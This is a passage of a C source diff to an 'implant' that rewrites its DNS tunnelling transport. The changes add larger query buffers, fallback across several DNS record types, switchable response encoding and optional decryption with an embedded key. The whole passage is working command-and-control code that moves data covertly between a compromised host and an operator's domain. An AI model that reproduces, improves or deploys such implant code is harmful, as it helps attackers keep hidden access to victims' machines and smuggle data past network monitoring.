             if (dns_send_query(s, &srv, tid, q, qlen, &pacc) < 0) {
@@ -521,29 +734,44 @@ static int dns_post(const implant_config *cfg, const void *body,
     }
 
     for (size_t i = 0; i < n_queries && rc != -1; i++) {
-        size_t off = i * DNS_CHUNK_MAX;
+        size_t off = i * DNS_CHUNK_CUR;
         size_t clen = stream_len > off ? stream_len - off : 0;
-        if (clen > DNS_CHUNK_MAX) {
-            clen = DNS_CHUNK_MAX;
+        if (clen > DNS_CHUNK_CUR) {
+            clen = DNS_CHUNK_CUR;
         }
 
-        unsigned char q[512];
+        unsigned char q[2048];
         size_t qlen = 0;
         char seq[16];
         snprintf(seq, sizeof(seq), "%u", (unsigned)i);
-        if (build_query(sid, seq, clen ? stream + off : NULL, clen,
-                        cfg->dns_domain, tid, q, sizeof(q), &qlen) != 0) {
+        debug_log("dns: request query %s (%lu chars%s)", seq,
+                  (unsigned long)clen,
+                  clen < DNS_CHUNK_CUR ? ", end marker" : "");
+        /* qtypes fallback: walk the candidate list (starting at the one
+         * that worked last, wrapping) until one gets a reply. */
+        int got = -1;
+        int build_fail = 0;
+        for (size_t a = 0; got < 0 && a < qtype_count; a++) {
+            size_t cand = (active + a) % qtype_count;
+            if (build_query(sid, seq, clen ? stream + off : NULL, clen,
+                            cfg->dns_domain, qtype_codes[cand], tid, q,
+                            sizeof(q), &qlen) != 0) {
+                build_fail = 1;
+                break;
+            }
+            got = dns_send_query(s, &srv, tid, q, qlen, &resp_stream);
+            if (got >= 0) {
+                active = cand;
+            }
+        }
+        if (build_fail) {
             debug_log("dns: query %s does not fit the datagram buffer", seq);
             rc = -1;
             break;
         }
-        debug_log("dns: request query %s (%lu chars%s)", seq,
-                  (unsigned long)clen,
-                  clen < DNS_CHUNK_MAX ? ", end marker" : "");
-        int got = dns_send_query(s, &srv, tid, q, qlen, &resp_stream);
         if (got < 0) {
-            debug_log("dns: request query %s failed", seq);
-            rc = -1; /* retries exhausted: fail the exchange */
+            debug_log("dns: request query %s failed on every qtype", seq);
+            rc = -1; /* every candidate exhausted: fail the exchange */
             break;
         }
         /* Upload progress: n_queries (full chunks + the end marker) is the
@@ -582,21 +810,36 @@ static int dns_post(const implant_config *cfg, const void *body,
             resp_data_chunks = 1;
         }
         for (int k = fetch_from;; k++) {
-            unsigned char q[512];
+            unsigned char q[2048];
             size_t qlen = 0;
             char seq[16];
             snprintf(seq, sizeof(seq), "f%d", k);
-            if (build_query(sid, seq, NULL, 0, cfg->dns_domain, tid, q,
-                            sizeof(q), &qlen) != 0) {
-                debug_log("dns: fetch query %s does not fit the datagram buffer",
-                          seq);
+            debug_log("dns: response fetch %s", seq);
+            /* Same fallback walk as the request phase, seeded at the
+             * candidate the request phase settled on. */
+            int got = -1;
+            int build_fail = 0;
+            for (size_t a = 0; got < 0 && a < qtype_count; a++) {
+                size_t cand = (active + a) % qtype_count;
+                if (build_query(sid, seq, NULL, 0, cfg->dns_domain,
+                                qtype_codes[cand], tid, q, sizeof(q),
+                                &qlen) != 0) {
+                    debug_log("dns: fetch query %s does not fit the datagram buffer",
+                              seq);
+                    build_fail = 1;
+                    break;
+                }
+                got = dns_send_query(s, &srv, tid, q, qlen, &resp_stream);
+                if (got >= 0) {
+                    active = cand;
+                }
+            }
+            if (build_fail) {
                 rc = -1;
                 break;
             }
-            debug_log("dns: response fetch %s", seq);
-            int got = dns_send_query(s, &srv, tid, q, qlen, &resp_stream);
             if (got < 0) {
-                debug_log("dns: response fetch %s failed", seq);
+                debug_log("dns: response fetch %s failed on every qtype", seq);
                 rc = -1;
                 break;
             }
@@ -610,7 +853,7 @@ static int dns_post(const implant_config *cfg, const void *body,
                 }
                 if (total_chars > 0) {
                     size_t total_packets =
-                        (total_chars + DNS_CHUNK_MAX - 1) / DNS_CHUNK_MAX;
+                        (total_chars + DNS_CHUNK_CUR - 1) / DNS_CHUNK_CUR;
                     if (dns_progress_due(resp_data_chunks, total_packets)) {
                         debug_log("dns: fetch progress %lu/%lu packets (%lu%%)",
                                   (unsigned long)resp_data_chunks,
@@ -628,7 +871,7 @@ static int dns_post(const implant_config *cfg, const void *body,
                 rc = -1;
                 break;
             }
-            if (got < (int)DNS_CHUNK_MAX) {
+            if (got < (int)DNS_CHUNK_CUR) {
                 debug_log("dns: short chunk (%d chars) ends the response", got);
                 break; /* short or empty: end of the response */
             }
@@ -639,26 +882,50 @@ static int dns_post(const implant_config *cfg, const void *body,
     if (rc == 0) {
         size_t out_len = 0;
         unsigned char *decoded =
-            b32_decode(resp_stream.data ? resp_stream.data : "",
-                       resp_stream.len, &out_len);
+            profile_decode(DNS_ENC_CUR, resp_stream.data ? resp_stream.data : "",
+                           resp_stream.len, &out_len);
         if (!decoded) {
-            debug_log("dns: out of memory decoding response");
+            debug_log("dns: response encoding mismatch (%lu chars)",
+                      (unsigned long)resp_stream.len);
             rc = -1;
-        } else {
-            debug_log("dns: response %lu chars -> %lu raw bytes",
-                      (unsigned long)resp_stream.len, (unsigned long)out_len);
-            char *body_out = xmalloc(out_len + 1);
+        } else if (HALITE_PROFILE_CRYPT_PRESENT) {
+            /* crypt: the decoded stream is nonce||ct of the whole frame. */
+            const uint8_t *key;
+            profile_crypt_key(&key);
+            char *body_out = (char *)xmalloc(out_len + 1);
             if (!body_out) {
-                debug_log("dns: out of memory copying response body");
                 xfree(decoded);
+                debug_log("dns: out of memory decrypting response");
+                rc = -1;
+            } else {
+                long flen = wirecrypt_decrypt(HALITE_PROFILE_CRYPT_MODE, key,
+                                              decoded, out_len,
+                                              (uint8_t *)body_out);
+                xfree(decoded);
+                if (flen < 0) {
+                    xfree(body_out);
+                    debug_log("dns: response crypt unit too short");
+                    rc = -1;
+                } else {
+                    body_out[flen] = '\0';
+                    resp->status = 200;
+                    resp->body = body_out;
+                    resp->body_len = (size_t)flen;
+                }
+            }
+        } else {
+            char *body_out = (char *)xmalloc(out_len + 1);
+            if (!body_out) {
+                xfree(decoded);
+                debug_log("dns: out of memory copying response body");
                 rc = -1;
             } else {
                 memcpy(body_out, decoded, out_len);
                 body_out[out_len] = '\0';
+                xfree(decoded);
                 resp->status = 200;
                 resp->body = body_out;
                 resp->body_len = out_len;
-                xfree(decoded);
             }
         }
     } else {
